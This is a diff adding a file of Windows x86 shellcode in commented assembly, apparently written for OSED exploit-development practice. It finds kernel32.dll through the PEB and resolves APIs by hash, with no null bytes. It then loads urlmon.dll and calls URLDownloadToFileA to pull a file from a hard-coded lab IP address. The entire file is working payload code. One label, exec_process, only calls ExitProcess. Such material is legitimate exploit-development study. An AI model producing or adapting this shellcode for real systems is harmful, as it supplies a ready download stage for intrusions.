@@ -1,0 +1,133 @@
+start:
+  mov ebp, esp                  ; Prepare new stack frame
+  add esp, 0xfffffdf0           ; instead of "sub esp, 0x210" we use add with negative offset to avoid nullbytes  
+
+find_kernel32:
+  xor ecx, ecx
+  mov esi, fs:[ecx + 0x30]      ; ESI = PEB
+  mov esi, [esi + 0xc]          ; ESI = PEB->Ldr
+  mov esi, [esi + 0x1c]         ; ESI = PEB->Ldr.InInitOrder
+
+next_module:
+  mov ebx, [esi + 0x8]          ; EBX = InInitOrder[X].base_address
+  mov edi, [esi + 0x20]         ; EDI = InInitOrder[X].module_name
+  mov esi, [esi]                ; ESI = InInitOrder.Flink (next)
+  cmp [edi + 12*2], cx          ; (Unicode) Check if module_name[12] equals zero, this means that the module name is 11 chars long (kernel32.dll)
+  jne next_module               ; If not move to the next entry
+
+find_sc_func:
+  jmp find_sc_func_bnc          ; Short jump
+
+find_sc_func_ret:
+  pop esi                       ; POP the return address (find_func) from the stack
+  mov [ebp + 0x04], esi         ; Save find_func address for later usage
+  jmp resolve_symbols_kernel32  ;
+
+find_sc_func_bnc:
+  call find_sc_func_ret         ; Relative call with negative offset, this will push find_func address to the stack
+
+
+find_func:
+  pushad                        ; Save all registers, kernel32.dll will be at EBX 
+  mov eax, [ebx + 0x3c]         ; Offset to the PE signature
+  mov edi, [ebx + eax + 0x78]   ; RVA of export table, PE->OptionalHeader->DataDirectory
+  add edi, ebx                  ; Address of export table 
+  mov ecx, [edi + 0x18]         ; Number of Names
+  mov eax, [edi + 0x20]         ; RVA of AddressOfNames
+  add eax, ebx                  ; Address of AddressOfNames array
+  mov [ebp - 4], eax            ; Save the above address for later
+
+find_func_loop:
+  jecxz find_func_end           ; Jump to end if ECX == 0
+  dec ecx                       ; Decrement the names counter
+  mov eax, [ebp - 4]            ; Restore the VMA of AddressOfNames
+  mov esi, [eax + ecx * 4]      ; Get the RVA of the symbol name
+  add esi, ebx                  ; Get the VMA of the symbol name
+
+compute_hash:
+  xor eax, eax                  ; Clear EAX
+  cdq                           ; Clear EDX (cdq = sign-extend the value in the EAX register into the EDX:EAX pair, in this case effectively zeoring EDX)
+  cld                           ; Clear direction register
+
+compute_hash_again:
+  lodsb                         ; Load the next byte of ESI into al
+  test al, al                   ; Check for null terminator
+  jz compute_hash_end           ; Jump to the end
+  ror edx, 0x0d                 ; Rotate EDX 13 bites to the right
+  add edx, eax                  ; Add the new byte to the accumolator
+  jmp compute_hash_again        ; Next iteration 
+
+compute_hash_end:
+
+find_func_compare:
+  cmp edx, [esp + 0x24]         ; Compare the hashed API with the one we supplied
+  jnz find_func_loop            ; If there is no match move to the next API
+  mov edx, [edi + 0x24]         ; RVA of AddressOfNameOrdinals
+  add edx, ebx                  ; VMA of AddressOfNameOrdinals
+  mov cx, [edx + 2*ecx]         ; Get the function ordinal
+  mov edx, [edi + 0x1c]         ; RVA of AddressOfFunctions
+  add edx, ebx                  ; VMA of AddressOfFunctions
+  mov eax, [edx + 4*ecx]        ; Get the function RVA
+  add eax, ebx                  ; Get the function VMA
+  mov [esp + 0x1c], eax         ; Save the address to stack version of EAX (from pushad)
+
+
+find_func_end:
+  popad
+  ret
+
+resolve_symbols_kernel32:
+  push 0xec0e4e8e               ; Push "LoadLibraryA" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x10], eax         ; Save the address of loadlibrarya
+  push 0x73e2d87e               ; Push "ExitProcess" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x14], eax         ; Save the address of ExitProcess for later
+
+load_urlmod_dll:
+  push 0x61616c6c
+  sub dword ptr [esp + 0x2], 0x61
+  sub dword ptr [esp + 0x3], 0x61
+  push 0x642e6e6f
+  push 0x6d6c7275  
+  push esp                      ; pointer to urlmon.dll
+  call dword ptr [ebp + 0x10]   ; LoadLibraryA('urlmon.dll')
+
+resolve_symbol_urlmon:
+  mov ebx, eax                  ; Set urlmon.dll as a base
+  add esp, 0xc
+  push 0x702f1a36               ; URLDownloadToFileA
+  call dword ptr [ebp + 0x4]    ; find_func
+  mov [ebp + 0x18], eax         ; Save the address for later
+
+download_file:
+  xor ecx, ecx
+  add esp, 0x10                 ; Clean the stack
+  push 0x616e7076
+  sub dword ptr [esp + 0x3], 0x61
+  push 0x6f2e6465
+  push 0x736f2f35
+  push 0x37312e35
+  push 0x342e3836
+  push 0x312e3239
+  push 0x312f2f3a
+  push 0x70747468
+  mov eax, esp                  ; Pointer to URL - http://192.168.45.175/osed.ovpn
+  push ecx
+  push 0x6766632e
+  push 0x6465736f  
+  mov ebx, esp                  ; Pointer to filename for Save - osed.cfg
+  push ecx
+  push ecx
+  push ebx
+  push eax
+  push ecx
+  call dword ptr [ebp + 0x18]   ; call URLDownloadToFileA
+
+
+exec_process:
+  add esp, 0x28                 ; clean the stack
+  xor ecx, ecx                  ; Zero out ecx
+  push ecx                      ; exit code
+  push 0xffffffff               ; process handle
+  call dword ptr [ebp + 0x14]   ; Call ExitProcess
